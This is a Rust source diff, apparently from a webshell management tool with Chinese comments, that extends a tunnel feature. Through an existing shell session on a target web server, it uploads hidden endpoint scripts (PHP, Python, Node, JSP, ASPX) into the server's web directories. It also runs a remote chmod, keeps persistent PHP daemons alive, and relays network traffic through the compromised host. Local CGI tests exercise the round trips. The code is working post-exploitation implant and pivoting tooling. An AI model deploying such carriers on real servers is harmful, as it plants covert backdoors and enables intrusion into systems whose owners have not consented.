@@ -33,6 +33,7 @@ use dosword_sdk::domain::AppSettings;
 use dosword_sdk::{Protocol, SessionState};
 
 use super::carrier::{CarrierDecision, CarrierMode, CarrierProbe};
+pub use super::endpoints::TunnelRuntime;
 use super::frame::{FRAME_HEADER_LEN, Frame, read_frame};
 use super::mux::{MuxConfig, MuxEngine, MuxEvent, Role, SendOutcome};
 
@@ -1077,6 +1078,7 @@ fn contains_bytes(haystack: &[u8], needle: &[u8]) -> bool {
 
 /// 已部署的 PHP 隧道载体（绑定到某条 `TunnelSession`）。
 pub struct DeployedCarrier {
+    pub runtime: TunnelRuntime,
     pub client: PhpCarrierClient,
     pub remote_path: String,
     pub endpoint_url: String,
@@ -1088,11 +1090,65 @@ pub struct DeployedCarrier {
     pub persistent: bool,
 }
 
-/// 把 PHP 隧道端点上传到目标目录并完成连通性与载体能力探测。
+/// 把 PHP 隧道端点上传到目标目录并完成连通性与载体能力探测（兼容旧入口）。
+pub fn deploy_php_carrier(
+    protocol: &dyn Protocol,
+    session: &dyn SessionState,
+    settings: &AppSettings,
+    shell_endpoint: &str,
+    remote_dir: Option<&str>,
+    current_dir: Option<&str>,
+    session_id: Option<&str>,
+) -> Result<DeployedCarrier, String> {
+    deploy_runtime_carrier(
+        TunnelRuntime::Php,
+        protocol,
+        session,
+        settings,
+        shell_endpoint,
+        remote_dir,
+        current_dir,
+        session_id,
+    )
+}
+
+/// 按 Shell 会话的协议/端点后缀选择运行时并部署对应隧道端点。
+pub fn deploy_tunnel_carrier(
+    protocol: &dyn Protocol,
+    session: &dyn SessionState,
+    settings: &AppSettings,
+    shell_endpoint: &str,
+    remote_dir: Option<&str>,
+    current_dir: Option<&str>,
+    session_id: Option<&str>,
+) -> Result<DeployedCarrier, String> {
+    if protocol.id() == "builtin.asp.v1" {
+        return Err(
+            "经典 ASP 隧道端点暂不支持（当前支持 PHP / JSP / ASPX / Python / Node）".to_string(),
+        );
+    }
+    let runtime = TunnelRuntime::from_protocol_id(protocol.id())
+        .or_else(|| TunnelRuntime::from_endpoint(shell_endpoint))
+        .unwrap_or(TunnelRuntime::Php);
+    deploy_runtime_carrier(
+        runtime,
+        protocol,
+        session,
+        settings,
+        shell_endpoint,
+        remote_dir,
+        current_dir,
+        session_id,
+    )
+}
+
+/// 把指定运行时的隧道端点上传到目标目录并完成连通性与载体能力探测。
 ///
 /// `shell_endpoint` 用于派生同目录端点 URL；`remote_dir` 优先于 `current_dir`。
-/// 探测失败会尽力删除已上传文件，避免在目标留下无用脚本。
-pub fn deploy_php_carrier(
+/// 探测失败会尽力删除已上传文件，避免在目标留下无用端点。
+#[allow(clippy::too_many_arguments)] // 部署参数固定（协议/会话/设置/端点/目录/会话 id）
+pub fn deploy_runtime_carrier(
+    runtime: TunnelRuntime,
     protocol: &dyn Protocol,
     session: &dyn SessionState,
     settings: &AppSettings,
@@ -1106,8 +1162,13 @@ pub fn deploy_php_carrier(
         uuid::Uuid::new_v4().simple(),
         uuid::Uuid::new_v4().simple()
     );
-    let payload = build_php_payload(&token);
-    let filename = format!(".dsw_t_{}.php", &token[..12]);
+    let token_hash = crate::policy::sha256_hex(&token);
+    let payload = match runtime {
+        TunnelRuntime::Php => build_php_payload(&token),
+        other => super::endpoints::build_payload(other, &token_hash)
+            .ok_or_else(|| format!("{} 隧道端点尚未支持", other.label()))?,
+    };
+    let filename = format!(".dsw_t_{}.{}", &token[..12], runtime.extension());
     let dir = remote_dir
         .map(str::trim)
         .filter(|value| !value.is_empty())
@@ -1123,6 +1184,11 @@ pub fn deploy_php_carrier(
     protocol
         .write_file(session, &remote_path, payload.as_bytes(), settings)
         .map_err(|error| format!("上传隧道载体失败（{remote_path}）：{error}"))?;
+    // CGI/脚本型运行时可能需要可执行位（如 Python / Node CGI）；尽力设置，失败不阻塞。
+    if matches!(runtime, TunnelRuntime::Python | TunnelRuntime::Node) {
+        let quoted = remote_path.replace('\'', "'\\''");
+        let _ = protocol.execute_command(session, &format!("chmod 755 '{quoted}'"), settings);
+    }
 
     let client = PhpCarrierClient::new(endpoint_url.clone(), token.clone(), settings);
     if let Err(error) = client.ping() {
@@ -1141,15 +1207,21 @@ pub fn deploy_php_carrier(
     if decision.mode == CarrierMode::ShortPoll {
         let _ = protocol.delete_path(session, &remote_path, settings);
         client.destroy();
-        return Err(
-            "目标链路缓冲了流式响应，无法建立 PHP DualChannel 隧道载体（请关闭反代缓冲或改用其它载体）"
-                .to_string(),
-        );
+        return Err(format!(
+            "目标链路缓冲了流式响应，无法建立 {} DualChannel 隧道端点（请关闭反代缓冲或改用其它载体）",
+            runtime.label()
+        ));
     }
-    // 尝试拉起常驻 PHP 端点；失败则继续用旧版每请求 pull 循环（短连接）。
-    let _ = client.ensure_persistent();
+    // 仅 PHP 端点支持常驻 CLI daemon；其它运行时保持非持久每 pull 窗口模式。
+    let persistent = if runtime == TunnelRuntime::Php {
+        let _ = client.ensure_persistent();
+        client.is_persistent()
+    } else {
+        false
+    };
     Ok(DeployedCarrier {
-        persistent: client.is_persistent(),
+        runtime,
+        persistent,
         client,
         remote_path,
         endpoint_url,
@@ -1277,6 +1349,109 @@ mod tests {
             error.contains("重置") || error.contains("拒绝") || error.contains("超时"),
             "{error}"
         );
+        deployed.client.destroy();
+    }
+
+    fn tool_available(name: &str) -> bool {
+        std::process::Command::new(name)
+            .arg("--version")
+            .output()
+            .map(|output| output.status.success())
+            .unwrap_or(false)
+    }
+
+    fn deploy_cgi_runtime_carrier(runtime: TunnelRuntime) -> Option<(CgiServer, DeployedCarrier)> {
+        if !tool_available("python3") || (runtime == TunnelRuntime::Node && !tool_available("node"))
+        {
+            return None;
+        }
+        let root = std::env::temp_dir().join(format!(
+            "dsw-tunnel-{}-{}",
+            runtime.label().to_ascii_lowercase(),
+            uuid::Uuid::new_v4().simple()
+        ));
+        let cgi_bin = root.join("cgi-bin");
+        std::fs::create_dir_all(&cgi_bin).unwrap();
+        let server = CgiServer::start(root);
+        let ext = runtime.extension();
+        let shell_endpoint = format!("http://127.0.0.1:{}/cgi-bin/shell.{ext}", server.port);
+        let settings = AppSettings::default();
+        let deployed = deploy_tunnel_carrier(
+            &FileOnlyProtocol,
+            &DummySession,
+            &settings,
+            &shell_endpoint,
+            Some(cgi_bin.to_str().unwrap()),
+            None,
+            None,
+        )
+        .expect("部署 CGI 运行时隧道端点");
+        assert_eq!(deployed.runtime, runtime);
+        Some((server, deployed))
+    }
+
+    #[test]
+    fn deploy_python_endpoint_round_trip_through_cgi() {
+        let Some((_server, deployed)) = deploy_cgi_runtime_carrier(TunnelRuntime::Python) else {
+            eprintln!("跳过：未检测到 python3");
+            return;
+        };
+        assert_eq!(deployed.runtime, TunnelRuntime::Python);
+        assert!(deployed.endpoint_url.ends_with(".py"));
+        assert!(!deployed.persistent, "Python CGI 端点应为非持久模式");
+        assert_eq!(deployed.decision.mode, CarrierMode::DualChannel);
+        let payload = std::fs::read_to_string(&deployed.remote_path).unwrap();
+        assert!(!payload.contains(&deployed.token));
+        assert!(payload.contains("hashlib.sha256"));
+        let ips = deployed
+            .client
+            .resolve_host("localhost")
+            .expect("目标侧解析");
+        assert!(!ips.is_empty(), "Python resolve 应返回 localhost IP");
+
+        let target = EchoTarget::start(b"PY:");
+        let reply = deployed
+            .client
+            .transact(&target.addr(), b"hello python endpoint", 5000)
+            .expect("经 Python 端点完成往返");
+        assert_eq!(reply, b"PY:hello python endpoint");
+        let big_target = EchoTarget::start(b"PYBIG:");
+        let big = vec![b'p'; 300 * 1024];
+        let big_reply = deployed
+            .client
+            .transact(&big_target.addr(), &big, 10_000)
+            .expect("Python 端点大载荷往返（窗口更新）");
+        assert_eq!(big_reply.len(), 6 + big.len());
+        assert_eq!(&big_reply[..6], b"PYBIG:");
+        assert_eq!(&big_reply[6..], &big[..]);
+        deployed.client.destroy();
+    }
+
+    #[test]
+    fn deploy_node_endpoint_round_trip_through_cgi() {
+        let Some((_server, deployed)) = deploy_cgi_runtime_carrier(TunnelRuntime::Node) else {
+            eprintln!("跳过：未检测到 python3 或 node");
+            return;
+        };
+        assert_eq!(deployed.runtime, TunnelRuntime::Node);
+        assert!(deployed.endpoint_url.ends_with(".js"));
+        assert!(!deployed.persistent, "Node 端点应为非持久模式");
+        assert_eq!(deployed.decision.mode, CarrierMode::DualChannel);
+        let payload = std::fs::read_to_string(&deployed.remote_path).unwrap();
+        assert!(!payload.contains(&deployed.token));
+        assert!(payload.contains("timingSafeEqual"));
+        let ips = deployed
+            .client
+            .resolve_host("localhost")
+            .expect("目标侧解析");
+        assert!(!ips.is_empty(), "Node resolve 应返回 localhost IP");
+
+        let target = EchoTarget::start(b"JS:");
+        let reply = deployed
+            .client
+            .transact(&target.addr(), b"hello node endpoint", 5000)
+            .expect("经 Node 端点完成往返");
+        assert_eq!(reply, b"JS:hello node endpoint");
         deployed.client.destroy();
     }
 }
